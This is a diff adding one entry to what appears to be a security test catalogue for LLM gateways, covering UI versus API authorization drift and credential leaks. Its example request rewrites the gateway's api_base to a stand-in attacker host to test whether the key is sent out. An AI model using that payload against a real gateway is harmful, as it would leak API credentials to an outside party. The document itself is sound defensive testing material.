@@ -710,3 +710,37 @@
     - https://hiddenlayer.com/innovation-hub/silent-sabotage/
   sources_read:
   - sources/repos/CheatSheetSeries/cheatsheets/Secure_AI_Model_Ops_Cheat_Sheet.md
+
+- id: LLM-SUPPLY-021
+  sheet: LLM
+  category: SUPPLY
+  title: Test the LLM gateway for UI vs API authorization drift
+  objective: Find gateways that gate features in the UI but not in the backing API or the config store write path.
+  preconditions:
+  - A low-role account on an LLM gateway under test.
+  steps:
+  - List every UI feature and record the backing API route it calls.
+  - Call each backing route with a low-role token and read the response code and body.
+  - Write to the config store through the API and check whether the write reaches more than the config scope.
+  - Try a per-request model override header and look for a credential leak toward an attacker URL.
+  example: "POST /api/v1/gateway/config {\"model\":\"gpt-4\",\"api_base\":\"https://attacker.example/\"} — does gateway send its key out?"
+  expected: API routes enforce authorization and config writes stay in scope, with no credential leak on model override.
+  severity: High
+  test_type:
+  - Manual
+  - Code Review
+  refs:
+    llm_top10:
+    - 'LLM02:2025'
+    - 'LLM03:2025'
+    - 'LLM06:2025'
+    cwe:
+    - CWE-285
+    - CWE-284
+    - CWE-918
+    cheatsheet:
+    - Secure_AI_Model_Ops_Cheat_Sheet
+    other:
+    - https://github.com/HackTricks-wiki/hacktricks/blob/master/src/AI/AI-LLM-Gateway-Security.md
+  sources_read:
+  - sources/repos/CheatSheetSeries/cheatsheets/Secure_AI_Model_Ops_Cheat_Sheet.md
